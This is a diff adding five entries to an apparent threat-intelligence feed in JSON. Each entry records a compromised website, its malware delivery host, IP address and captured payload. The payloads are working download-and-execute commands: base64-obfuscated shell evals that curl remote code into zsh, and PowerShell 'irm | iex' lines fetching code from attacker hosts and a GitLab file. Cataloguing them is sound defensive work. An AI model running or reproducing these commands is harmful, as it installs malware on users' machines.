@@ -1016,5 +1016,107 @@
     ],
     "ReportId": "cmxolr09717590omlut74p9mb",
     "ScannedAt": "2026-12-15T11:12:27.048000+00:00"
+  },
+  {
+    "UrlDomain": "alwahadomestic.ae",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "74.81.69.203"
+    ],
+    "Related": [],
+    "Payload": "_741a=042b0cc289;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wL2U2ODMzNDE5YTMyNWVmNTc0NDUxZmM5ZDJkODBmYjAyYTlhZGVmZDc4NTY4ZThlZGI3YWNhNzllOTg5ZTVjMzQnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxopkol917aq0oml35pkb221",
+    "ScannedAt": "2026-12-15T12:59:30.609000+00:00"
+  },
+  {
+    "UrlDomain": "melofi.com.vn",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "103.77.162.43"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29955655",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_5e82=8b300ddb;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wL2VlYjgyNjlmNDIzMmFjMTczMTVlM2RlYWY5MzE3NjM1YzgzOWFmMDZlYzc0ZmVjNTA5NmY5YTk5ODFmNTRhMWInKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxopjm5o17ab0omlvs4xpk56",
+    "ScannedAt": "2026-12-15T12:58:40.817000+00:00"
+  },
+  {
+    "UrlDomain": "travelindiadifferently.fr",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/e225ce7365973240"
+    ],
+    "IP": [
+      "162.241.253.243"
+    ],
+    "Related": [],
+    "Payload": "irm 'browser.older-codes.beer/e225ce7365973240'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/e225ce7365973240"
+    ],
+    "ReportId": "cmxopieqy17920omll81ir14a",
+    "ScannedAt": "2026-12-15T12:57:44.552000+00:00"
+  },
+  {
+    "UrlDomain": "giraautomecanica.com.br",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba"
+    ],
+    "IP": [
+      "191.6.210.241"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba"
+    ],
+    "ReportId": "cmxoph4uf177q0omlxmootkb8",
+    "ScannedAt": "2026-12-15T12:56:45.059000+00:00"
+  },
+  {
+    "UrlDomain": "smoothpaintinggroup.com.au",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "162.159.134.42"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxopg611176c0omlmtn4n92i",
+    "ScannedAt": "2026-12-15T12:55:59.870000+00:00"
   }
 ]
